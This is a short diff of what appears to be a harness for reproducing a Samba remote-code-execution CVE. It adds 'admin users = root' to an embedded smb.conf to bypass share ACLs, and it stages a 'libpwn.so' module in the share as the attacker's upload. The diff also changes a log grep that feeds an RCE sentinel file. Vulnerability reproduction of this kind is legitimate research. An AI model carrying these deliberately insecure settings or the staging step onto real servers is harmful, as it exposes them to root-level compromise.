@@ -891,6 +891,10 @@ browseable = yes
 # the anonymous/guest token denied even reads on a 0777 dir (runs 70-95):
 # force the file operations onto root
 force user = root
+# runs 116-126: the anonymous vuid is pinned write-denied (W0 with FILE_
+# WRITE_DATA opened, the writeX answered ACCESS_DENIED, and FILE_GENERIC_
+# WRITE was denied at the open) - admin users bypasses share ACLs entirely
+admin users = root
 """
 # The arm wrapper: the staging of the module at /scratch/share is the
 # harness stand-in for the CVE's attacker upload step (a writable-share
@@ -962,7 +966,7 @@ cp /bin/libpwn.so /scratch/share/libpwn.sek
 # run 123: the report must stay under the 128-byte read cap - ONE 38-char
 # smbd decision line only (runs 116-122: ACCESS_DENIED on a write through
 # a force-user-root share)
-tail -c 100000 /scratch/smbd.log 2>/dev/null | grep -iE "denied|force|can_write|check_permission|write" | tail -1 | cut -c1-38 >> /scratch/rce-sentinel
+tail -c 100000 /scratch/smbd.log 2>/dev/null | grep -iE "read_only|forced|can_write|denied|read only" | tail -1 | cut -c1-38 >> /scratch/rce-sentinel
 sleep 60
 """
 P6_PASSWD = (b"root:x:0:0:root:/root:/bin/false\n"
